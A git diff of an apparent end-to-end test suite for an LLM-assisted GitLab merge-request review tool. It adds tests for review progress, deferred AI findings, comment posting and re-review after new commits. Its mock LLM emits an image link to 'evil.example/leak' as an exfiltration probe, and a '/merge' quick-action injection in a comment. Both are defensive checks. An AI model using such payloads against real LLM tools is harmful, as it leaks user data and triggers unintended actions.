@@ -29,7 +29,8 @@ const files = Array.from({ length: 35 }, (_, i) => {
 // 场景：r=rapid，l=legacy；parallel=并排；fbf=逐个文件；overview=从 Overview 开始；viewed=首个文件已收起
 const SCENES = { rapid: 'rapid overview viewed', parallel: 'rapid parallel', fbf: 'rapid fbf', legacy: 'legacy' };
 const IIDS = Object.fromEntries(Object.keys(SCENES).map((s, i) => [String(201 + i), s]));
-const page = (scene) => `<!doctype html><title>MR</title><style>body{margin:0}diff-file{display:block;margin-bottom:16px}tr{height:20px}.rd-diff-file[data-virtual]{content-visibility:auto;contain-intrinsic-size:auto 100px}</style><body>
+IIDS['307'] = 'review'; SCENES.review = 'rapid checked';
+const page = (scene) => `<!doctype html><meta name="csrf-token" content="csrf-mock"><title>MR</title><style>body{margin:0}diff-file{display:block;margin-bottom:16px}tr{height:20px}.rd-diff-file[data-virtual]{content-visibility:auto;contain-intrinsic-size:auto 100px}</style><body>
 <div class="diffs-tab" style="position:fixed;right:0"><a href="#" data-action="diffs">Changes</a></div>
 <nav style="position:fixed;width:200px;height:100vh;overflow:auto"></nav>
 <main data-app style="margin-left:220px"></main><script>
@@ -52,9 +53,10 @@ function body(f){const L=lines(f);
 function make(f,full){const d=document.createElement(has('legacy')?'div':'diff-file');d.id=f.h;const closed=f.c&&!full;
   if(has('legacy')){d.className='diff-file file-holder';d.innerHTML=closed?'<button data-testid="expand-button">Expand</button>':body(f);
     const b=d.querySelector('button');if(b)b.onclick=()=>setTimeout(()=>d.innerHTML=body(f),200);return d}
-  d.innerHTML='<article class="rd-diff-file" data-virtual="x"><details data-file-body '+(has('viewed')&&f===files[0]?'':'open')+'><summary></summary>'
+  d.innerHTML='<article class="rd-diff-file" data-virtual="x"><input type="checkbox" data-viewed-checkbox data-click="toggleViewed" '+(has('checked')&&f===files[0]?'checked':'')+'><details data-file-body '+(has('viewed')&&f===files[0]?'':'open')+'><summary></summary>'
     +(closed?'<button data-click="showChanges">Show changes</button>':body(f))+'</details></article>';
-  const b=d.querySelector('[data-click]');if(b)b.onclick=()=>setTimeout(()=>d.replaceWith(make(f,true)),200);return d}
+  d.querySelector('[data-viewed-checkbox]').onclick=(e)=>{d.querySelector('details').open=!e.target.checked;if(e.target.checked)d.firstChild.scrollIntoView({block:'nearest',behavior:'instant'})}; // 同 GitLab 的 collapseByUser
+  const b=d.querySelector('[data-click=showChanges]');if(b)b.onclick=()=>setTimeout(()=>d.replaceWith(make(f,true)),200);return d}
 function start(){ if(main.dataset.on)return;main.dataset.on=1;
   const stream=!has('fbf')&&!has('legacy');
   nav.innerHTML=files.map((f)=>'<div class="'+(stream?'is-loading':'')+'"><div data-file-row="'+f.h+'">'+f.p+'</div></div>').join('');
@@ -69,7 +71,20 @@ if(!has('overview'))start();
 
 const F = (i) => `src/module${i}/Service${i}.ts`;
 const llmLog = [];
-let head = 'sha1', leaked = 0;
+let head = 'sha1', leaked = 0, reviewV2 = false;
+// 第 12 行：校验失败仍继续下单
+const BUGGY = { old_path: 'src/Order.ts', new_path: 'src/Order.ts', diff: `@@ -8,3 +8,9 @@
+ export async function placeOrder(item: Item, amount: number) {
++  // 校验失败时必须拒绝下单
++  const available = await stock.check(item.id);
++  if (!available) {
++    log.warn('not available, item ' + item.id);
++  }
++  await orders.create(item.id, amount);
+   return { ok: true };
+ }
+` };
+const posts = [], writes = []; // writes：除 LLM、MCP 外的全部写请求
 // 模拟 LLM：根据最后一条用户消息决定行为
 async function mockLlm(req, res) {
   let raw = '';
@@ -94,6 +109,12 @@ async function mockLlm(req, res) {
     send({ reasoning_content: '需要搜索' });
     send({ tool_calls: [{ index: 0, id: 'c1', type: 'function', function: { name: 'search_diff', arguments: '{"query":' } }, { index: 1, id: 'c2', type: 'function', function: { name: 'read_file', arguments: '{"path":"src/other.ts"}' } }] });
     send({ tool_calls: [{ index: 0, function: { arguments: '"value_30_7 "}' } }] }, 'tool_calls');
+    return end();
+  }
+  if (q.includes('检查整个 MR') && !afterTool) {
+    const f = (path, line, o) => ({ title: `疑点${line}`, path, line, severity: 'high', detail: `见 [[${path}:${line}]]`, comment: '请确认幂等\n/merge', ...o });
+    send({ reasoning_content: '机密推理' });
+    send({ tool_calls: [{ index: 0, id: 'f1', type: 'function', function: { name: 'record_findings', arguments: JSON.stringify({ findings: [f(F(30), 13), f(F(3), 10, { severity: 'low' }), f(F(3), 9999)] }) } }] }, 'tool_calls');
     return end();
   }
   for (const s of ['结论见 [[', `${F(30)}:13]]，`, `另见 [[${F(30)}:9999]]。\n\n`, '<img src="https://evil.example/a.png"> ![x](https://evil.example/leak?d=1)\n\n', '```\n建议补充测试\n```']) send({ content: s });
@@ -127,14 +148,27 @@ const server = createServer({ key: readFileSync(join(tmp, 'k.pem')), cert: readF
   if (u.pathname === '/mcp') return void mockMcp(req, res);
   const json = (d, h = {}) => { res.writeHead(200, { 'content-type': 'application/json', ...h }); res.end(JSON.stringify(d)); };
   if (u.pathname === '/login') { res.writeHead(200, { 'content-type': 'text/html', 'set-cookie': '_gitlab_session=t; path=/; Secure; HttpOnly; SameSite=None' }); return res.end('ok'); }
+  if (req.method !== 'GET') {
+    writes.push(u.pathname);
+    let raw = '';
+    req.on('data', (c) => { raw += c; }).on('end', () => {
+      if (raw.includes('DROP')) return req.socket.destroy();
+      const ok = req.headers['x-csrf-token'] === 'csrf-mock' && /_gitlab_session=t/.test(req.headers.cookie ?? '') && !raw.includes('FAIL');
+      if (ok) posts.push({ path: u.pathname, body: JSON.parse(raw) });
+      res.writeHead(ok ? 201 : 400, { 'content-type': 'application/json' }); res.end(ok ? '{"id":1}' : '{"message":"400 Bad request - 位置无效"}');
+    });
+    return;
+  }
   if (!u.pathname.startsWith('/api/')) { res.writeHead(200, { 'content-type': 'text/html' }); return res.end(page(IIDS[u.pathname.match(/merge_requests\/(\d+)/)?.[1]])); }
   if (!/_gitlab_session=t/.test(req.headers.cookie ?? '')) { res.writeHead(401); return res.end('{}'); }
   const pageNo = +(u.searchParams.get('page') ?? 1), per = +(u.searchParams.get('per_page') ?? 20);
   const list = (a) => json(a.slice((pageNo - 1) * per, pageNo * per), { 'x-total': a.length, 'x-next-page': pageNo * per < a.length ? pageNo + 1 : '' });
   if (u.pathname.includes('/repository/files/')) { res.writeHead(200); return res.end('line one\nline two'); }
-  if (u.pathname.endsWith('/diffs')) return list(files);
+  const v2 = reviewV2 && u.pathname.includes('/307');
+  if (u.pathname.endsWith('/308/diffs')) return list([BUGGY]);
+  if (u.pathname.endsWith('/diffs')) return list(v2 ? files.map((f, i) => (i === 30 ? { ...f, diff: f.diff.replace('+5,42', '+5,43').replace('legacy();\n+', 'legacy();\n+  const inserted = 1;\n+') } : f)) : files);
   if (/\/(discussions|commits|pipelines|versions)$/.test(u.pathname)) return list([{}]);
-  if (/\/demo%2Forder-service\/merge_requests\/\d+$/.test(u.pathname)) return json({ title: /30[56]$/.test(u.pathname) ? `${u.pathname.endsWith('5') ? 'ABC-7' : 'DEMO-1234'} 下单前校验库存` : '下单时支持批量计算', description: u.pathname.endsWith('305') ? `设计见 ${DOC_URL.replace(/[^/]+$/, 'Order+design')}` : '示例', source_branch: 'feat', target_branch: 'main', project_id: 7, diff_refs: { head_sha: head, base_sha: 'base' } });
+  if (/\/demo%2Forder-service\/merge_requests\/\d+$/.test(u.pathname)) return json({ title: /30[56]$/.test(u.pathname) ? `${u.pathname.endsWith('5') ? 'ABC-7' : 'DEMO-1234'} 下单前校验库存` : '下单时支持批量计算', description: u.pathname.endsWith('305') ? `设计见 ${DOC_URL.replace(/[^/]+$/, 'Order+design')}` : '示例', source_branch: 'feat', target_branch: 'main', project_id: 7, diff_refs: { head_sha: v2 ? 'sha2' : head, base_sha: 'base', start_sha: 'start' } });
   res.writeHead(404); res.end('{}');
 });
 await new Promise((r) => server.listen(0, '127.0.0.1', r));
@@ -412,6 +446,111 @@ async function realRefs(b) {
   check(/^全文,(全文|部分内容)$/.test(tags), `真实资料应可读取：${tags}`);
 }
 
+/** 疑点标记、审阅进度、先人后 AI、发布评论，以及新提交后的处理。 */
+async function review(b) {
+  const { mr, panel, errors } = await b.open('307');
+  await importCfg(panel, { ...MOCK, llms: [{ ...MOCK.llms[0], model: 'm3' }] });
+  const tab = (n) => panel.getByRole('tab', { name: new RegExp(`^${n}`) }), tabText = async (n, want) => until(async () => (await tab(n).textContent()) === want, `标签应为「${want}」，实际「${await tab(n).textContent()}」`);
+  const turns = (n) => until(async () => (await panel.locator('.turn footer').count()) === n, `第 ${n} 轮回答完成`);
+  const pageBox = (i) => mr.locator(`[id="${sha(F(i))}"] [data-viewed-checkbox]`);
+  await tabText('进度', '进度 1/35'); // 沿用页面上已有的 Viewed 勾选
+  await pageBox(34).waitFor({ state: 'attached' });
+
+  // 下一个未看
+  await tab('进度').click();
+  await panel.getByRole('button', { name: '下一个未看' }).click();
+  await until(async () => inView(await rowTop(mr, 1, 6)), '跳到下一个未看的文件');
+  // 勾选其他文件时页面保持原位；勾选正在看的文件后，不得退回上一个文件
+  const row = (i) => panel.locator('.files li').filter({ hasText: `Service${i}.ts` }), settle = () => new Promise((r) => setTimeout(r, 700));
+  const openAt = async (i) => { await row(i).locator('.link').click(); await until(async () => inView(await rowTop(mr, i, 6)) && (await row(i).getAttribute('aria-current')) === 'true', `打开 Service${i}`); await settle(); };
+  await openAt(10);
+  const stay = await rowTop(mr, 10, 6);
+  for (const i of [25, 11, 2]) for (const on of [true, false]) {
+    await row(i).locator('input').setChecked(on); await settle();
+    const y = await rowTop(mr, 10, 6);
+    check(y !== null && Math.abs(y - stay) <= 2, `${on ? '勾选' : '取消'} Service${i} 后页面应停在原位（原 ${stay}，现 ${y}）`);
+  }
+  for (const i of [10, 34]) {
+    await openAt(i);
+    await row(i).locator('input').check(); await settle();
+    const cur = Number((await panel.locator('.files li[aria-current]').textContent()).match(/Service(\d+)/)[1]);
+    check(cur === i || cur === i + 1, `看完 Service${i} 后当前文件应为它或下一个，实际 Service${cur}`);
+    await row(i).locator('input').uncheck(); await settle();
+  }
+  // 先人后 AI
+  await panel.getByRole('button', { name: '设置' }).click();
+  await panel.getByLabel(/先人后 AI/).check();
+  await panel.getByRole('button', { name: '返回' }).click();
+  await tab('疑点').click();
+  await panel.getByRole('button', { name: '检查整个 MR' }).click();
+  await turns(1);
+  check((await tab('疑点').textContent()) === '疑点', '看完文件前不显示疑点数');
+  check(!(await panel.locator('.turn').textContent()).includes('机密推理'), '先人后 AI 时不显示思考过程');
+  const req = (q) => llmLog.findLast((x) => x.body.model === 'm3' && x.raw.includes(q));
+  check(req('检查整个 MR').raw.includes('先人后 AI') && req('检查整个 MR').body.messages.at(-1).content.includes('9999 不在本 MR 的 diff 中'), '告知模式，并退回不真实的位置');
+  await tab('疑点').click();
+  await panel.getByText('有 2 条 AI 疑点暂不显示').waitFor();
+  check(!(await panel.locator('.finding').count()), '疑点内容不显示');
+  // 双向同步 Viewed
+  await tab('进度').click();
+  check(!(await panel.locator('.files').textContent()).includes('条疑点'), '进度列表不泄露疑点位置');
+  await panel.getByLabel(`已看完 ${F(30)}`).check();
+  await until(() => pageBox(30).isChecked(), '面板勾选同步到页面');
+  await tabText('疑点', '疑点 1');
+  await pageBox(3).click();
+  await tabText('进度', '进度 3/35'); await tabText('疑点', '疑点 2');
+  await shot(panel, 'progress');
+  // 判断疑点；误报告知 LLM
+  await tab('疑点').click();
+  await shot(panel, 'findings');
+  const item = (n) => panel.locator('.finding').filter({ hasText: n });
+  await item('疑点10').getByRole('button', { name: '误报' }).click();
+  await tabText('疑点', '疑点 1');
+  await tab('对话').click();
+  await panel.getByLabel('问题').fill('再看看'); await panel.getByLabel('问题').press('Enter');
+  await turns(2);
+  check(req('问题：再看看').body.messages.findLast((m) => m.role === 'user').content.includes(`[用户判定为误报] ${F(3)}:10`), '误报告知 LLM');
+  // 从疑点发评论：编辑、二次确认、转义
+  await tab('疑点').click();
+  await item('疑点13').getByRole('button', { name: '写评论' }).click();
+  await panel.getByText('以 / 开头的行会自动转义').waitFor();
+  await item('疑点13').getByRole('button', { name: '立即发布' }).click();
+  await panel.getByRole('button', { name: '确认发布，所有人可见' }).waitFor();
+  check(!writes.length, '二次确认前不得发送');
+  await shot(panel, 'comment');
+  await item('疑点13').getByRole('button', { name: '存为待提交评论' }).click();
+  await item('疑点13').getByText('已存为待提交评论').waitFor();
+  check(posts.length === 1 && posts[0].path === '/api/v4/projects/demo%2Forder-service/merge_requests/307/draft_notes', `草稿接口：${JSON.stringify(posts)}`);
+  check(JSON.stringify(posts[0].body) === JSON.stringify({ note: '请确认幂等\n\\/merge', position: { position_type: 'text', base_sha: 'base', start_sha: 'start', head_sha: 'sha1', old_path: F(30), new_path: F(30), new_line: 13 } }), `草稿内容：${JSON.stringify(posts[0].body)}`);
+  check((await item('疑点13').getByRole('button', { name: '确认', exact: true }).getAttribute('aria-pressed')) === 'true', '发评论后视为确认');
+  // 从回答发评论：失败、结果不明、成功
+  await tab('对话').click();
+  const last = panel.locator('.turn').last(), box = panel.getByLabel('评论内容');
+  await last.getByRole('button', { name: '写评论' }).click();
+  check((await box.inputValue()) === '建议补充测试', '预填回答中的草稿');
+  await box.fill('FAIL'); await last.getByRole('button', { name: '存为待提交评论' }).click();
+  await last.getByText('HTTP 400').waitFor();
+  await box.fill('DROP'); await last.getByRole('button', { name: '存为待提交评论' }).click();
+  await last.getByText('评论可能已经发出').waitFor();
+  await box.fill('整体意见'); await last.getByLabel(/评论在/).uncheck();
+  await last.getByRole('button', { name: '立即发布' }).click();
+  await last.getByRole('button', { name: '确认发布，所有人可见' }).click();
+  await box.waitFor({ state: 'detached' });
+  check(posts.length === 2 && posts[1].path.endsWith('/307/discussions') && JSON.stringify(posts[1].body) === '{"body":"整体意见"}', `发布内容：${JSON.stringify(posts[1])}`);
+  // 新提交：改动过的文件需重看，疑点按内容重新定位
+  reviewV2 = true;
+  await panel.reload();
+  await tabText('进度', '进度 2/35');
+  await tab('进度').click();
+  await panel.locator('.files li').filter({ hasText: 'Service30.ts' }).getByText('有更新').waitFor();
+  await tab('疑点').click();
+  await item('疑点13').getByText('基于旧版本提出').waitFor();
+  check((await item('疑点13').locator('.cite').first().textContent()) === 'Service30.ts:14', '按内容重新定位：' + (await item('疑点13').locator('.cite').first().textContent()));
+  await panel.getByRole('button', { name: '设置' }).click();
+  await panel.getByText('确认 1，误报 1').waitFor();
+  check(!errors.length, `页面报错：${errors.join('；')}`);
+}
+
 async function realJira(b) {
   const { panel } = await b.open('304');
   await panel.locator('.composer, .settings').first().waitFor();
@@ -421,6 +560,27 @@ async function realJira(b) {
   await until(async () => (await panel.locator('.turn footer').count()) === 1, '真实 Jira 作答', 60_000);
   const steps = await panel.locator('.steps li').evaluateAll((e) => e.map((x) => `${x.className}:${x.textContent}`));
   check(steps.some((x) => x.startsWith('ok:jira · jira_')), `应成功调用 Jira：${steps.join('|')}`);
+}
+
+/** 真实 LLM 能否把明显缺陷记入疑点清单，并在先人后 AI 模式下不在正文透露。 */
+async function realFindings(b) {
+  const { panel } = await b.open('308');
+  const cfg = JSON.parse(readFileSync('crc-config.local.json', 'utf8'));
+  await importCfg(panel, { ...cfg, ui: { ...cfg.ui, reviewFirst: true } });
+  await panel.getByRole('tab', { name: '疑点' }).click();
+  await panel.getByRole('button', { name: '检查整个 MR' }).click();
+  await until(async () => (await panel.locator('.turn footer').count()) === 1, '真实 LLM 检查完成', 90_000);
+  const answer = await panel.locator('.turn').innerText();
+  await panel.getByRole('tab', { name: '疑点' }).click();
+  await panel.getByText(/条 AI 疑点暂不显示/).waitFor();
+  await panel.getByRole('tab', { name: '进度' }).click();
+  await panel.getByLabel('已看完 src/Order.ts').check();
+  await panel.getByRole('tab', { name: '疑点' }).click();
+  const at = (await panel.locator('.finding > .small .cite').allTextContents()).join('|');
+  await shot(panel, 'real-findings');
+  mark(`真实 LLM 记录的疑点位置：${at}`);
+  check(/Order\.ts:(1[0-4])\b/.test(at), `应定位到缺陷附近：${at}`);
+  check(!/Order\.ts:\d/.test(answer), `正文不应透露位置：${answer.slice(0, 300)}`);
 }
 
 async function realLlm(b) {
@@ -441,26 +601,28 @@ const results = [];
 const only = process.env.CRC_ONLY; // 只运行名称包含该文字的场景
 const job = async (name, fn) => { if (only && !name.includes(only)) return; try { await fn(); results.push(true); mark(`通过　${name}`); } catch (e) { results.push(false); mark(`失败　${name}：${e.message.split('\n').slice(0, 4).join(' ')}`); } };
 const real = existsSync('crc-config.local.json');
-const [b1, b2, b3, b4, b5, b6, b7] = await Promise.all([browser('p1'), browser('p2'), browser('p3'), real ? browser('p4') : null, real ? browser('p5') : null, browser('p6'), real ? browser('p7') : null]);
+const [b1, b2, b3, b4, b5, b6, b7, b8, b9] = await Promise.all([browser('p1'), browser('p2'), browser('p3'), real ? browser('p4') : null, real ? browser('p5') : null, browser('p6'), real ? browser('p7') : null, browser('p8'), real ? browser('p9') : null]);
 mark('浏览器已启动');
 { const { mr, panel } = await b1.open('200'); await importCfg(panel, MOCK); await panel.close(); await mr.close(); } // 四个场景共用配置，先导入一次
 try {
   await Promise.all([
-    ...Object.entries(IIDS).map(([iid, s]) => job(`交互（${s}）`, () => interactions(b1, iid, s))),
+    job('疑点、进度与评论', () => review(b8)),
+    ...Object.entries(IIDS).filter(([, s]) => s !== 'review').map(([iid, s]) => job(`交互（${s}）`, () => interactions(b1, iid, s))),
     job('设置与分享', () => settings(b2)),
     job('MCP、SKILL 与导读', () => phase2(b3)),
     job('参考资料', () => references(b6)),
-    ...(real ? [job('真实 LLM 提问', () => realLlm(b4)), job('真实 LLM 调用真实 Jira', () => realJira(b5)), job('真实参考资料', () => realRefs(b7))] : []),
+    ...(real ? [job('真实 LLM 提问', () => realLlm(b4)), job('真实 LLM 记录疑点', () => realFindings(b9)), job('真实 LLM 调用真实 Jira', () => realJira(b5)), job('真实参考资料', () => realRefs(b7))] : []),
   ]);
   await job('安全与缓存', async () => {
     check(!leaked, '不得请求外部图片地址');
+    check(writes.every((p) => /\/merge_requests\/307\/(draft_notes|discussions)$/.test(p)), `只允许评论类写请求：${writes.join('|')}`);
     check(llmLog.every((x) => !x.raw.includes('secret')), '密钥不得进入请求正文');
     const p = llmLog.filter((x) => x.body.model === 'm' && !x.raw.includes('ABC-7')).map((x) => JSON.stringify(x.body.messages.slice(0, 2)));
     check(new Set(p).size === 1, `固定前缀应逐字一致，实际 ${new Set(p).size} 种`);
     check(llmLog.some((x) => x.body.max_tokens === 1), '应发送预热请求');
   });
 } finally {
-  await Promise.all([b1, b2, b3, b4, b5, b6, b7].map((b) => b?.ctx.close()));
+  await Promise.all([b1, b2, b3, b4, b5, b6, b7, b8, b9].map((b) => b?.ctx.close()));
   server.closeAllConnections(); server.close();
   rmSync(tmp, { recursive: true, force: true, maxRetries: 5 });
 }
